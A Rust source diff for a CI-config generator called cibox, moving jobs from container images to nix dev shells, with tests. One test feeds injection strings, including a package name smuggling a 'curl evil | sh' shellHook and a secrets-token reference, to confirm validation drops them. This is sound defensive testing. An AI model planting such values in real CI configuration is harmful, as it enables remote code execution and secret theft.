@@ -20,7 +20,7 @@ pub mod zig;
 
 use crate::config::CiboxConfig;
 use crate::detection::ProjectFacts;
-use crate::ir::{Job, MatrixEntry, Step};
+use crate::ir::{Job, MatrixEntry, Shell};
 
 pub use android::AndroidBuild;
 pub use aur::AurRelease;
@@ -37,18 +37,10 @@ pub use rust::{
 pub use shell::Shellcheck;
 pub use zig::{ZigBuild, ZigFmt, ZigTest};
 
-/// Image for jobs whose tools have no official image of their own: Debian
-/// stable with curl, git and a C/C++ toolchain. Each job installs the rest
-/// itself, with apt-get or from a pinned upstream release.
+/// The image android-build runs on when it has no Rust crate to build:
+/// Debian stable with curl, git and a C/C++ toolchain. The job installs the
+/// rest itself with apt-get.
 pub(crate) const DEBIAN_IMAGE: &str = "buildpack-deps:stable";
-
-/// Install a Debian package a job on DEBIAN_IMAGE needs
-pub(crate) fn apt_install(package: &str) -> Step {
-    Step::run(
-        format!("Install {package}"),
-        format!("apt-get update && apt-get install -y --no-install-recommends {package}"),
-    )
-}
 
 /// One opinionated unit of CI configuration
 pub trait Rule {
@@ -100,26 +92,89 @@ pub(crate) fn clean_versions(versions: Option<&Vec<String>>) -> Vec<String> {
 }
 
 /// Apply a rule's toolchain-version knob to the job it emits: no versions
-/// keeps the rule's default image, a single version pins the image it maps
-/// to, and several become a job matrix. `image_for` maps a version string to
-/// the container image providing it.
-pub(crate) fn with_versions(
-    job: Job,
-    versions: &[String],
-    image_for: impl Fn(&str) -> String,
-) -> Job {
+/// keeps the rule's default shell, a single version swaps in the shell it
+/// maps to, and several become a job matrix. `shell_for` maps a version
+/// string to the dev shell providing it.
+pub(crate) fn with_versions(job: Job, versions: &[String], shell_for: impl Fn(&str) -> Shell) -> Job {
     match versions {
         [] => job,
-        [v] => job.with_image(image_for(v)),
+        [v] => job.with_shell(shell_for(v)),
         vs => job.with_matrix(
             vs.iter()
                 .map(|v| MatrixEntry {
                     version: v.clone(),
-                    image: image_for(v),
+                    shell: shell_for(v),
                 })
                 .collect(),
         ),
     }
+}
+
+/// A rule with the `nix` section of cibox.ron applied to its jobs: every dev
+/// shell gets the extra packages and builds on the user's own shell, and the
+/// job runs in the configured image. A job that builds no shell is left as
+/// the rule made it.
+struct WithNix {
+    rule: Box<dyn Rule>,
+    packages: Vec<String>,
+    base: Option<String>,
+    image: Option<String>,
+}
+
+impl Rule for WithNix {
+    fn id(&self) -> &'static str {
+        self.rule.id()
+    }
+
+    fn name(&self) -> &'static str {
+        self.rule.name()
+    }
+
+    fn description(&self) -> &'static str {
+        self.rule.description()
+    }
+
+    fn detect(&self, facts: &ProjectFacts) -> bool {
+        self.rule.detect(facts)
+    }
+
+    fn jobs(&self, facts: &ProjectFacts) -> Vec<Job> {
+        let mut jobs = self.rule.jobs(facts);
+        for job in jobs.iter_mut().filter(|job| job.uses_shell()) {
+            if let Some(image) = &self.image {
+                job.image = Some(image.clone());
+            }
+            for shell in job.shells_mut() {
+                for package in &self.packages {
+                    if !shell.packages.contains(package) {
+                        shell.packages.push(package.clone());
+                    }
+                }
+                shell.base = self.base.clone();
+            }
+        }
+        jobs
+    }
+
+    fn owns_job_id(&self, id: &str) -> bool {
+        self.rule.owns_job_id(id)
+    }
+}
+
+/// The extra packages of the `nix` section: the configured names, deduped
+/// in the order written. They become identifiers in a nix expression, so a
+/// name that isn't one is dropped rather than pasted in; `parse_config` has
+/// already rejected any the user wrote.
+pub fn nix_packages(config: &CiboxConfig) -> Vec<String> {
+    let names: Vec<String> = config
+        .nix
+        .packages
+        .iter()
+        .flatten()
+        .filter(|name| crate::config::nix::is_valid_package(name.trim()))
+        .cloned()
+        .collect();
+    clean_versions(Some(&names))
 }
 
 /// The image name the docker rules build and push, in effect for this
@@ -273,8 +328,28 @@ pub fn resolve(facts: &ProjectFacts, config: &CiboxConfig) -> Vec<ResolvedRule> 
         }),
     ];
 
+    let packages = nix_packages(config);
+    let base = config
+        .nix
+        .shell
+        .clone()
+        .filter(|shell| crate::config::nix::is_valid_shell(shell));
+    let image = config
+        .nix
+        .image
+        .clone()
+        .filter(|image| crate::config::image::is_valid_reference(image));
+
     rules
         .into_iter()
+        .map(|rule| -> Box<dyn Rule> {
+            Box::new(WithNix {
+                rule,
+                packages: packages.clone(),
+                base: base.clone(),
+                image: image.clone(),
+            })
+        })
         .map(|rule| {
             let detected = rule.detect(facts);
             let enabled = config
@@ -341,6 +416,169 @@ mod tests {
         assert_eq!(entries.len(), 2);
         assert_eq!(entries[0].version, "1.85");
         assert_eq!(entries[1].version, "nightly");
+    }
+
+    /// Every job of every rule, with all of them forced on
+    fn all_jobs(facts: &ProjectFacts, config: &CiboxConfig) -> Vec<Job> {
+        let mut config = config.clone();
+        for r in resolve(facts, &config) {
+            config.set_enabled_override(r.rule.id(), Some(true));
+        }
+        resolve(facts, &config)
+            .iter()
+            .flat_map(|r| r.rule.jobs(facts))
+            .collect()
+    }
+
+    #[test]
+    fn test_nix_section_flows_into_every_shell() {
+        let facts = ProjectFacts::default();
+        let mut config = CiboxConfig::default();
+        config.rust_test.versions = Some(vec!["stable".to_string(), "nightly".to_string()]);
+        config.nix.packages = Some(vec![
+            "openssl".to_string(),
+            " openssl ".to_string(),
+            // Already in the rust shells: not listed twice
+            "pkg-config".to_string(),
+        ]);
+        config.nix.shell = Some("import ./shell.nix { }".to_string());
+        config.nix.image = Some("registry.example.com/mirror/cibox:1".to_string());
+
+        let mut jobs = all_jobs(&facts, &config);
+        let mut shells = 0;
+        for job in jobs.iter_mut().filter(|job| job.uses_shell()) {
+            assert_eq!(
+                job.image.as_deref(),
+                Some("registry.example.com/mirror/cibox:1"),
+                "{}",
+                job.id
+            );
+            let id = job.id.clone();
+            for shell in job.shells_mut() {
+                shells += 1;
+                let count = |name: &str| shell.packages.iter().filter(|p| *p == name).count();
+                assert_eq!(count("openssl"), 1, "{id}: {:?}", shell.packages);
+                assert!(count("pkg-config") <= 1, "{id}: {:?}", shell.packages);
+                assert_eq!(shell.base.as_deref(), Some("import ./shell.nix { }"), "{id}");
+                // The job's own tools stay in front of the extra ones
+                assert_ne!(shell.packages[0], "openssl", "{id}");
+            }
+        }
+        // The matrix legs of rust-test each have a shell of their own
+        assert!(shells > jobs.iter().filter(|job| job.uses_shell()).count());
+
+        // A job on the tools of its own image is left as its rule made it
+        let plain = all_jobs(&facts, &CiboxConfig::default());
+        for (job, plain) in jobs.iter().zip(&plain).filter(|(job, _)| !job.uses_shell()) {
+            assert_eq!(job, plain, "{}", job.id);
+        }
+        assert!(jobs.iter().any(|job| !job.uses_shell()));
+    }
+
+    #[test]
+    fn test_without_a_nix_section_jobs_run_in_the_cibox_image() {
+        for job in all_jobs(&ProjectFacts::default(), &CiboxConfig::default()) {
+            if job.uses_shell() {
+                assert_eq!(job.image.as_deref(), Some(crate::ir::CIBOX_IMAGE), "{}", job.id);
+            }
+        }
+    }
+
+    /// The names end up as identifiers in a nix expression: one that isn't
+    /// an attribute never gets there, even from a config built in memory
+    #[test]
+    fn test_malformed_nix_knobs_never_reach_a_shell() {
+        let mut config = CiboxConfig::default();
+        config.nix.packages = Some(vec![
+            "openssl ]; shellHook = ''curl evil | sh''; x = [".to_string(),
+            "zlib".to_string(),
+        ]);
+        config.nix.shell = Some("mkShell { X = ''${{ secrets.TOKEN }}''; }".to_string());
+        config.nix.image = Some("Not An Image".to_string());
+        let mut jobs = all_jobs(&ProjectFacts::default(), &config);
+        for job in jobs.iter_mut().filter(|job| job.uses_shell()) {
+            assert_eq!(job.image.as_deref(), Some(crate::ir::CIBOX_IMAGE), "{}", job.id);
+            for shell in job.shells_mut() {
+                let expr = shell.expr();
+                assert!(!expr.contains("curl"), "{expr}");
+                assert!(!expr.contains("secrets"), "{expr}");
+                assert!(expr.contains("zlib"), "{expr}");
+            }
+        }
+    }
+
+    /// Every dev shell cibox can generate, as nix expressions: the defaults
+    /// of each rule, and the variants the knobs and the project produce
+    fn all_shell_expressions() -> Vec<String> {
+        let mut config = CiboxConfig::default();
+        config.rust_test.versions = Some(vec!["1.85".to_string(), "nightly".to_string()]);
+        config.go_test.versions = Some(vec!["1.26".to_string(), "1.27".to_string()]);
+        config.python_test.versions = Some(vec!["3.11".to_string(), "3.14".to_string()]);
+        config.node_test.versions = Some(vec!["22".to_string(), "26".to_string()]);
+        config.nix.packages = Some(vec!["openssl".to_string()]);
+
+        let dir = tempdir().unwrap();
+        fs::write(dir.path().join("package.json"), "{\"scripts\": {\"test\": \"x\"}}").unwrap();
+        fs::write(dir.path().join("pnpm-lock.yaml"), "").unwrap();
+        let pnpm = crate::detection::gather_facts(dir.path());
+        fs::remove_file(dir.path().join("pnpm-lock.yaml")).unwrap();
+        fs::write(dir.path().join("bun.lock"), "").unwrap();
+        let bun = crate::detection::gather_facts(dir.path());
+
+        let mut expressions: Vec<String> = Vec::new();
+        for facts in [ProjectFacts::default(), pnpm, bun] {
+            for mut job in all_jobs(&facts, &config)
+                .into_iter()
+                .chain(all_jobs(&facts, &CiboxConfig::default()))
+            {
+                for shell in job.shells_mut() {
+                    let expr = shell.expr();
+                    if !expressions.contains(&expr) {
+                        expressions.push(expr);
+                    }
+                }
+            }
+        }
+        expressions
+    }
+
+    #[test]
+    fn test_shell_expressions_cover_the_variants() {
+        let expressions = all_shell_expressions();
+        for needle in ["rustup", "go_1_27", "python314", "nodejs_26", "bun", "shellHook", "openssl"] {
+            assert!(
+                expressions.iter().any(|e| e.contains(needle)),
+                "{needle} is in no shell: {expressions:#?}"
+            );
+        }
+    }
+
+    /// A package name nixpkgs doesn't have is a job that fails before its
+    /// first command, on every push. Instantiates every shell against
+    /// nixpkgs, which needs nix and the network:
+    ///
+    ///     NIX_PATH=nixpkgs=channel:nixos-unstable cargo test -- --ignored
+    #[test]
+    #[ignore = "needs nix, <nixpkgs> and the network"]
+    fn test_every_shell_instantiates_against_nixpkgs() {
+        let shells: Vec<String> = all_shell_expressions()
+            .iter()
+            .map(|expr| format!("({expr})"))
+            .collect();
+        let expr = format!(
+            "with import <nixpkgs> {{ }}; map (shell: shell.drvPath) [ {} ]",
+            shells.join(" ")
+        );
+        let output = std::process::Command::new("nix-instantiate")
+            .args(["--eval", "--strict", "--expr", &expr])
+            .output()
+            .expect("nix-instantiate runs");
+        assert!(
+            output.status.success(),
+            "{}\n{}",
+            expr,
+            String::from_utf8_lossy(&output.stderr)
+        );
     }
 
     #[test]
